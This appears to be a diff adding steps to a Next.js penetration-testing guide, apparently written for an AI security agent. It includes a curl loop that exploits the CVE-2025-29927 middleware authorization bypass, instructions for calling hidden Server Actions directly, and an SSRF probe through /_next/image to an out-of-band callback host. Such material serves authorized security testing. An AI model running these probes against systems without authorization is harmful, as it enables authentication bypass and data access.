@@ -94,6 +94,14 @@ Inspect Network tab for POST requests with `Next-Action` header. Extract action 
 
 **Known Techniques**
 - `x-middleware-subrequest` header crafting (CVE-2025-29927): middleware-only authorization can be skipped on affected deployments. Resolve the installed branch and hosting protections from the advisory and provider configuration, then check whether external headers reach the origin and the destination enforces authorization independently ([advisory](https://github.com/vercel/next.js/security/advisories/GHSA-f82v-jwr5-mffw)).
+  Probe on a path the middleware protects (redirects you to login), comparing with the unauthenticated baseline:
+  ```bash
+  for v in middleware src/middleware pages/_middleware \
+           middleware:middleware:middleware:middleware:middleware \
+           src/middleware:src/middleware:src/middleware:src/middleware:src/middleware; do
+    printf '%-80s %s\n' "$v" "$(curl -s -o /dev/null -w '%{http_code} %{size_download}' -H "x-middleware-subrequest: $v" https://t/dashboard)"; done
+  ```
+  The repeated form applies to 13.2+ (recursion limit 5); a 200 with protected content where the baseline redirects is the finding. Get the version first: `browser_evaluate` → `() => window.next?.version`.
 - `x-nextjs-data` probing
 - Look for 307 + `x-middleware-rewrite`/`x-nextjs-redirect` headers
 
@@ -119,6 +127,7 @@ Middleware checks first value, handler uses last or array.
 - Authorization assumed from client state rather than enforced server-side
 - IDOR via object references in action payloads
 - Map action IDs from source maps to discover hidden actions
+- Call one directly: `POST <page path>` with headers `Next-Action: <40-hex action id from the client chunk>` and `Content-Type: text/plain;charset=UTF-8`, body = JSON array of the action's arguments (`["<object id>"]`). Run it as a low-privilege account and as no session; the action ids are in `/_next/static/chunks/*.js` (`createServerReference("…")`)
 
 ### RSC & Caching
 
@@ -175,7 +184,7 @@ Look for `_metadata`, `_internal`, `__typename` (GraphQL), nested sensitive obje
 
 **Remote Patterns**
 - Broad `images.domains`/`remotePatterns` in `next.config.js`
-- Test: internal hosts, IPv4/IPv6 variants, DNS rebinding
+- Probe: `/_next/image?url=https://img.<id>.oast.fun/a.png&w=64&q=75` — an interactsh hit from the target means remote patterns allow arbitrary hosts; then try internal hosts, IPv4/IPv6 variants, DNS rebinding, and a redirect from an allowed host (`ssrf`). The response is the image bytes only, so SSRF here is usually blind or limited to images
 
 **Custom Loaders**
 - Protocol smuggling via redirect chains
